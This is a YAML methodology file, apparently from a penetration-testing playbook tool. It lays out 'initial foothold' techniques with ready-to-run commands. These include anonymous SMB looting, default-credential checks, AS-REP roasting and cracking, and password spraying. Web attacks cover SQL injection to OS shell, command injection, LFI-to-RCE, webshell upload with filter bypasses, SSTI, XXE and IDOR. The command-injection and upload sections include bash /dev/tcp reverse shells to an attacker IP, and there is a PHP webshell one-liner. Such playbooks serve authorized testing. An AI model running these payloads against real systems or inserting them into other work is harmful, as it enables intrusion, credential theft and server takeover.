@@ -1,0 +1,437 @@
+id: phase-03-foothold
+title: Initial Foothold
+kind: methodology
+description: Exploit unauthenticated vulnerabilities, default credentials, password sprays, AS-REP roasting, or web flaws to obtain first shell or account.
+order: 3
+techniques:
+  - id: foothold-anon-access
+    title: Exploit Anonymous Access
+    phase: foothold
+    triggers:
+      requiresAnyFindings:
+        - writable-smb-share
+        - smb-available
+        - ftp-anon
+    commands:
+      - title: Recursively Mirror SMB Share
+        cmd: smbclient //{{TARGET}}/Public -N -c 'prompt OFF; recurse ON; mget *'
+        note: Download all accessible documents and scripts for offline secrets hunting.
+    edges:
+      - type: leadsTo
+        target: cred-attack-hunting
+        note: Analyze downloaded data for valid login secrets
+    priority: high
+    prerequisites:
+      - Anonymous read permission confirmed on SMB, FTP, or NFS
+    purpose: Download files from unprotected SMB shares, FTP roots, or NFS exports to recover cleartext credentials or private keys.
+    whatToLookFor:
+      - .config, .kdbx, .pfx, id_rsa, web.config, unattend.xml, password backup spreadsheets
+  - id: foothold-default-creds
+    title: Test Default & Vendor Credentials
+    phase: foothold
+    commands:
+      - title: Tomcat Default Credential Check
+        cmd: curl -s -u admin:admin http://{{TARGET}}:8080/manager/html | grep -i 'Tomcat Web Application Manager'
+        note: Test default Tomcat manager credentials for WAR deployment RCE.
+      - title: MSSQL SA Default Password Test
+        cmd: nxc mssql {{TARGET}} -u 'sa' -p 'sa' -p 'Password123!' -p ''
+        note: Test SA account with common factory passwords.
+    produces:
+      - type: valid-credential
+        title: Valid Credential Discovered
+    edges:
+      - type: leadsTo
+        target: cred-mgmt-validate
+        note: Determine scope of access with newly discovered credential
+    priority: high
+    prerequisites:
+      - Admin portal or database service discovered
+    purpose: Test known vendor defaults on administrative services (Tomcat manager:admin, Jenkins, Grafana admin:admin, MSSQL sa:sa).
+    whatToLookFor:
+      - HTTP 200 OK on authenticated endpoints
+      - Pwn3d! status indicator in NetExec
+  - id: foothold-asrep-roast
+    title: AS-REP Roasting on Discovered Usernames
+    phase: foothold
+    triggers:
+      ports:
+        - 88
+    commands:
+      - title: AS-REP Roast with impacket-GetNPUsers
+        cmd: impacket-GetNPUsers '{{DOMAIN|corp.local}}/' -usersfile users.txt -format hashcat -outputfile asrep.hashes -dc-ip {{TARGET}} -no-pass
+        note: Query domain controller for AS-REP hashes for all candidate usernames without authenticating.
+      - title: NetExec AS-REP Roast
+        cmd: nxc ldap {{TARGET}} -u users.txt -p '' --asreproast asrep_nxc.txt
+        note: Run AS-REP roast check across user list using NetExec.
+      - title: Crack Recovered AS-REP Hashes
+        cmd: hashcat -m 18200 asrep.hashes /usr/share/wordlists/rockyou.txt -o cracked_asrep.txt
+        note: Crack Kerberos 5 AS-REP etype 23 hashes offline.
+    produces:
+      - type: asrep-hash
+        title: AS-REP Hash Recovered
+      - type: valid-domain-cred
+        title: Valid Domain User Discovered
+    edges:
+      - type: leadsTo
+        target: cred-mgmt-validate
+        note: Validate cracked user credentials across SMB, LDAP, WinRM
+    priority: high
+    prerequisites:
+      - Kerberos port 88 active
+      - Target domain name known
+      - Candidate username list available
+    purpose: Request encrypted AS-REP responses for domain user accounts with DONT_REQ_PREAUTH set, crackable offline with Hashcat.
+    whatToLookFor:
+      - $krb5asrep$23$ hash strings successfully saved to output file
+      - Cracked plaintext passwords in cracked_asrep.txt
+  - id: foothold-spraying
+    title: Targeted Password Spraying
+    phase: foothold
+    commands:
+      - title: Inspect Password Lockout Policy First
+        cmd: nxc smb {{TARGET}} -u '' -p '' --pass-pol
+        note: Confirm Account Lockout Threshold before spraying to avoid locking enterprise accounts.
+      - title: Spray Single Password via NetExec
+        cmd: nxc smb {{TARGET}} -u users.txt -p 'Spring2024!' --continue-on-success
+        note: Spray single password against SMB service across all usernames.
+    edges:
+      - type: leadsTo
+        target: cred-mgmt-validate
+        note: Test successful credentials across all administrative interfaces
+    priority: medium
+    prerequisites:
+      - User account list
+      - Domain password lockout policy verified
+    purpose: Spray 1 or 2 high-probability passwords (e.g., Spring2024!, Welcome123!) across all discovered user accounts.
+    whatToLookFor:
+      - '[+] STATUS_SUCCESS / Pwn3d! indicators'
+      - Accounts requiring password change on next logon
+  - id: foothold-web-sqli
+    title: 'SQL Injection: Auth Bypass, Dump & RCE'
+    phase: foothold
+    triggers:
+      ports:
+        - 80
+        - 443
+        - 8080
+        - 8443
+        - 8000
+        - 8888
+      services:
+        - http
+        - https
+        - http-proxy
+        - http-alt
+    commands:
+      - title: Manual Boolean / Error Probe
+        cmd: curl -s "http://{{TARGET}}/item?id=1'" ; curl -s "http://{{TARGET}}/item?id=1'--+-"
+        note: A broken response on a lone quote and a normal one on '-- - strongly suggests injection.
+      - title: Login Form Auth Bypass Payloads
+        cmd: '# username field:  '' OR 1=1-- -   |   admin''-- -   |   '') OR (''1''=''1'
+        note: Classic tautology payloads to bypass authentication on vulnerable login forms.
+      - title: sqlmap Automated Enumeration
+        cmd: sqlmap -u 'http://{{TARGET}}/item?id=1' --batch --dbs --threads=4
+        note: Fingerprint the DBMS and list databases; add --tables --dump to extract user/credential tables.
+      - title: sqlmap to OS Shell (stacked queries / xp_cmdshell / INTO OUTFILE)
+        cmd: sqlmap -u 'http://{{TARGET}}/item?id=1' --batch --os-shell
+        note: Attempt direct OS command execution where the DBMS and privileges allow (MSSQL xp_cmdshell, MySQL FILE priv, PostgreSQL).
+    produces:
+      - type: sqli-vuln
+        title: SQL Injection Confirmed
+      - type: valid-credential
+        title: Credentials Dumped via SQLi
+      - type: web-rce
+        title: Web RCE / OS Shell Achieved
+    edges:
+      - type: requires
+        target: perhost-http-tech
+        note: Needs mapped endpoints and parameters first
+      - type: leadsTo
+        target: cred-mgmt-validate
+        note: Reuse dumped DB credentials against SMB, SSH, WinRM, and other portals
+    priority: high
+    prerequisites:
+      - Web application with form fields, URL parameters, or JSON bodies reachable
+    purpose: Confirm injectable parameters, bypass login forms, extract credential tables, and (on supported stacks) pivot to OS command execution.
+    whatToLookFor:
+      - SQL errors, differing content length on true/false conditions, or time delays on SLEEP() payloads
+      - Dumped users/passwords/hashes tables → feed to the Loot Locker and crack offline
+      - FILE/write privileges (MySQL INTO OUTFILE, MSSQL xp_cmdshell) enabling webshell drop or RCE
+  - id: foothold-web-cmdi
+    title: OS Command Injection
+    phase: foothold
+    triggers:
+      ports:
+        - 80
+        - 443
+        - 8080
+        - 8443
+        - 8000
+        - 8888
+      services:
+        - http
+        - https
+        - http-proxy
+        - http-alt
+    commands:
+      - title: Injection Separators to Try
+        cmd: '# ;id   |   | id   |   || id   |   & id   |   `id`   |   $(id)   |   %0aid (newline)'
+        note: Append these to a parameter value; a successful uid=/gid= in the response confirms execution.
+      - title: Blind OOB / Time-Based Confirmation
+        cmd: curl -s "http://{{TARGET}}/ping?host=127.0.0.1%3B%20sleep%205"
+        note: If the response is delayed ~5s, command execution is blind but present. Swap sleep for a curl/nslookup to your box for OOB proof.
+      - title: commix Automated Exploitation
+        cmd: commix --url='http://{{TARGET}}/ping?host=127.0.0.1' -p host --os-cmd='id'
+        note: Automatically detect and exploit command injection, then drop to an interactive pseudo-shell.
+      - title: Spawn Reverse Shell
+        cmd: '# payload:  ;bash -c ''bash -i >& /dev/tcp/{{ATTACKER_IP}}/443 0>&1''   (URL-encode before sending)'
+        note: Catch with nc -lvnp 443 on your attacking host once execution is confirmed.
+    produces:
+      - type: cmd-injection
+        title: Command Injection Confirmed
+      - type: web-rce
+        title: Web RCE / Reverse Shell
+      - type: shell-obtained
+        title: Interactive Shell Established
+    edges:
+      - type: leadsTo
+        target: cred-attack-hunting
+        note: Search config files and history for reusable secrets
+    priority: high
+    prerequisites:
+      - Feature that likely shells out (network tools, file processing, export/convert, admin utilities)
+    purpose: Inject shell metacharacters into parameters passed to system calls (ping, DNS lookup, file conversion, export features) to run arbitrary commands.
+    whatToLookFor:
+      - Command output (uid=, directory listings) reflected in the HTTP response
+      - Timing delays or OOB DNS/HTTP callbacks for blind injection
+      - The service account context (www-data, apache, IIS APPPOOL) you land as
+  - id: foothold-web-lfi
+    title: Local File Inclusion → RCE
+    phase: foothold
+    triggers:
+      ports:
+        - 80
+        - 443
+        - 8080
+        - 8443
+        - 8000
+        - 8888
+      services:
+        - http
+        - https
+        - http-proxy
+        - http-alt
+    commands:
+      - title: Baseline File Read
+        cmd: curl -s 'http://{{TARGET}}/?page=../../../../etc/passwd' ; curl -s 'http://{{TARGET}}/?page=....//....//....//etc/passwd'
+        note: Confirm traversal; try nested ....// to defeat naive ../ stripping. On Windows target C:\Windows\win.ini.
+      - title: PHP Wrapper Source Disclosure
+        cmd: curl -s 'http://{{TARGET}}/?page=php://filter/convert.base64-encode/resource=index.php' | base64 -d
+        note: Exfiltrate PHP source (DB creds, hidden endpoints) without executing it.
+      - title: LFI to RCE via data:// or Log Poisoning
+        cmd: curl -s 'http://{{TARGET}}/?page=data://text/plain,<?php system($_GET[c]);?>&c=id'
+        note: If allow_url_include is on, data:// runs inline PHP. Otherwise poison /var/log/apache2/access.log via a crafted User-Agent and include it.
+      - title: FUZZ for Includable Files
+        cmd: ffuf -u 'http://{{TARGET}}/?page=FUZZ' -w /usr/share/seclists/Fuzzing/LFI/LFI-Jhaddix.txt -fs 0
+        note: Spray a curated LFI payload list to find working traversal and wrapper combinations.
+    produces:
+      - type: lfi-vuln
+        title: Local File Inclusion Confirmed
+      - type: valid-credential
+        title: Source / Config Disclosed
+      - type: web-rce
+        title: LFI Escalated to RCE
+    edges:
+      - type: leadsTo
+        target: cred-mgmt-validate
+        note: Reuse DB/app credentials recovered from source or config files
+    priority: high
+    prerequisites:
+      - A parameter that loads a file/page/template (page=, file=, lang=, template=, view=)
+    purpose: Read sensitive files through include()/path parameters, then escalate to code execution via log poisoning, PHP wrappers, or session files.
+    whatToLookFor:
+      - Contents of /etc/passwd, web.config, or application source in the response
+      - Writable/readable log files, PHP session paths, or /proc/self/environ for poisoning
+      - allow_url_include / allow_url_fopen enabling data:// and RFI
+  - id: foothold-web-upload
+    title: Arbitrary File Upload → Webshell
+    phase: foothold
+    triggers:
+      ports:
+        - 80
+        - 443
+        - 8080
+        - 8443
+        - 8000
+        - 8888
+      services:
+        - http
+        - https
+        - http-proxy
+        - http-alt
+    commands:
+      - title: Generate a Webshell
+        cmd: 'echo ''<?php system($_GET["c"]); ?>'' > shell.php   # or: weevely generate <pass> shell.php'
+        note: Minimal PHP webshell; use .phtml/.php5/.phar or language-appropriate (.aspx, .jsp) depending on the stack.
+      - title: Common Filter Bypasses
+        cmd: '# shell.php.jpg | shell.pHp | shell.php%00.jpg | double ext | magic bytes GIF89a; | Content-Type: image/png'
+        note: Rotate extension, case, null-byte, double-extension, magic-byte, and MIME tricks against the validator.
+      - title: Trigger & Execute
+        cmd: curl -s 'http://{{TARGET}}/uploads/shell.php?c=id'
+        note: Locate the upload path (often /uploads, /files, /images) then call the shell with a command.
+      - title: Upgrade to Reverse Shell
+        cmd: curl -s 'http://{{TARGET}}/uploads/shell.php' --data-urlencode 'c=bash -c "bash -i >& /dev/tcp/{{ATTACKER_IP}}/443 0>&1"'
+        note: Catch with nc -lvnp 443 to move from command execution to an interactive shell.
+    produces:
+      - type: file-upload-vuln
+        title: Unrestricted File Upload
+      - type: webshell-uploaded
+        title: Webshell Deployed
+      - type: web-rce
+        title: Web RCE via Upload
+    edges:
+      - type: leadsTo
+        target: cred-attack-hunting
+        note: Search application config and OS for reusable secrets
+    priority: high
+    prerequisites:
+      - An upload feature (avatar, document, import, attachment) with a reachable storage path
+    purpose: Bypass upload filters to plant a server-side script (webshell) and obtain command execution in the web root.
+    whatToLookFor:
+      - HTTP 200 and a predictable storage URL for the uploaded file
+      - Which checks are enforced (extension, MIME, magic bytes, size) and which can be bypassed
+      - Alternate executable extensions the web server maps (.phtml, .phar, .asp, .aspx, .jsp)
+  - id: foothold-web-ssti
+    title: Server-Side Template Injection → RCE
+    phase: foothold
+    triggers:
+      ports:
+        - 80
+        - 443
+        - 8080
+        - 8443
+        - 8000
+        - 8888
+      services:
+        - http
+        - https
+        - http-proxy
+        - http-alt
+    commands:
+      - title: Polyglot Detection Probe
+        cmd: '# submit:  ${{7*7}}  and  {{7*7}}  and  <%= 7*7 %>  and  #{7*7}'
+        note: A reflected 49 indicates template evaluation; which payload fires identifies the engine.
+      - title: Jinja2 (Python) RCE
+        cmd: '{{ self.__init__.__globals__.__builtins__.__import__(''os'').popen(''id'').read() }}'
+        note: Classic Jinja2 sandbox escape to OS command execution.
+      - title: Twig (PHP) RCE
+        cmd: '{{ [''id'']|filter(''system'') }}'
+        note: 'Twig filter abuse to invoke system(). Freemarker: <#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}.'
+      - title: tplmap Automated
+        cmd: tplmap -u 'http://{{TARGET}}/page?name=John' --os-shell
+        note: Automatically fingerprint the engine and attempt an OS shell.
+    produces:
+      - type: ssti-vuln
+        title: SSTI Confirmed
+      - type: web-rce
+        title: Web RCE via SSTI
+    priority: high
+    prerequisites:
+      - Input reflected into a rendered page (profile names, search, email templates, error pages)
+    purpose: Detect when user input is rendered by a template engine (Jinja2, Twig, Freemarker, Velocity) and escalate to command execution.
+    whatToLookFor:
+      - Arithmetic payloads evaluated (7*7 → 49) rather than echoed literally
+      - Which engine responds (dictates the exploit payload)
+      - Command output returned inline, confirming RCE
+  - id: foothold-web-xxe
+    title: XML External Entity (XXE) → File Read / SSRF
+    phase: foothold
+    triggers:
+      ports:
+        - 80
+        - 443
+        - 8080
+        - 8443
+        - 8000
+        - 8888
+      services:
+        - http
+        - https
+        - http-proxy
+        - http-alt
+    commands:
+      - title: Classic In-Band File Read
+        cmd: |-
+          # body:
+          # <?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>
+        note: Define an external entity pointing at a local file and reference it where the response echoes the value.
+      - title: Send the Payload
+        cmd: 'curl -s -X POST ''http://{{TARGET}}/api/xml'' -H ''Content-Type: application/xml'' --data-binary @xxe.xml'
+        note: Submit the crafted XML; the targeted file content appears in the reflected element.
+      - title: SSRF to Internal Service
+        cmd: '# <!ENTITY x SYSTEM "http://127.0.0.1:8080/admin">   or cloud metadata http://169.254.169.254/latest/meta-data/'
+        note: Swap the file:// URI for an internal http:// target to pivot through the server.
+      - title: Blind OOB Exfiltration
+        cmd: '# host an external DTD on your box, reference it to leak file contents via a parameterised entity to your server'
+        note: Use when the response is not reflected; the parser calls back to your DTD with the data.
+    produces:
+      - type: xxe-vuln
+        title: XXE Confirmed
+      - type: valid-credential
+        title: Internal File / Config Disclosed
+    edges:
+      - type: leadsTo
+        target: perhost-http-tech
+        note: Enumerate internal-only services exposed through the XXE/SSRF primitive
+    priority: medium
+    prerequisites:
+      - 'An endpoint that accepts XML (SOAP, SAML, file import, API with Content-Type: application/xml)'
+    purpose: Abuse an XML parser that resolves external entities to read local files, reach internal services (SSRF), or exfiltrate data out-of-band.
+    whatToLookFor:
+      - File contents (/etc/passwd, win.ini) reflected in the XML response
+      - SSRF reachability of 127.0.0.1 services and cloud metadata endpoints
+      - Out-of-band callbacks to your listener for blind cases
+  - id: foothold-web-idor
+    title: IDOR, Forced Browsing & Parameter Tampering
+    phase: foothold
+    triggers:
+      ports:
+        - 80
+        - 443
+        - 8080
+        - 8443
+        - 8000
+        - 8888
+      services:
+        - http
+        - https
+        - http-proxy
+        - http-alt
+    commands:
+      - title: Horizontal IDOR Sweep
+        cmd: 'ffuf -u ''http://{{TARGET}}/api/invoice/FUZZ'' -H ''Cookie: session={{SESSION}}'' -w <(seq 1 500) -mc 200 -fr ''Not authorized'''
+        note: Enumerate object IDs you should not own; 200s for others’ records confirm IDOR.
+      - title: Vertical Escalation / Role Tamper
+        cmd: '# change role=user→role=admin, isAdmin:false→true in body/JWT/cookie; or browse /admin, /manage, /api/admin directly'
+        note: Test whether privileged endpoints and parameters are enforced server-side.
+      - title: Forced Browsing to Hidden Functions
+        cmd: 'ffuf -u ''http://{{TARGET}}/FUZZ'' -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -H ''Cookie: session={{SESSION}}'' -mc 200,302,403'
+        note: Discover admin/debug/dev endpoints that lack authorization checks.
+    produces:
+      - type: idor-vuln
+        title: Broken Access Control (IDOR)
+      - type: web-admin-portal
+        title: Privileged Function Reached
+    edges:
+      - type: leadsTo
+        target: cred-mgmt-validate
+        note: Harvest other users’ credentials/tokens exposed via broken access control
+    priority: medium
+    prerequisites:
+      - Authenticated or semi-authenticated access, or object references in requests (id=, uuid, user=, role=)
+    purpose: Manipulate identifiers, roles, and hidden endpoints to access other users’ data or administrative functions.
+    whatToLookFor:
+      - Other users’ records returned by incrementing/altering IDs or UUIDs
+      - Admin functionality reachable by low-privilege users or direct URL
+      - Client-side-only access control (hidden buttons, role flags) enforced nowhere else
+triggers: {}
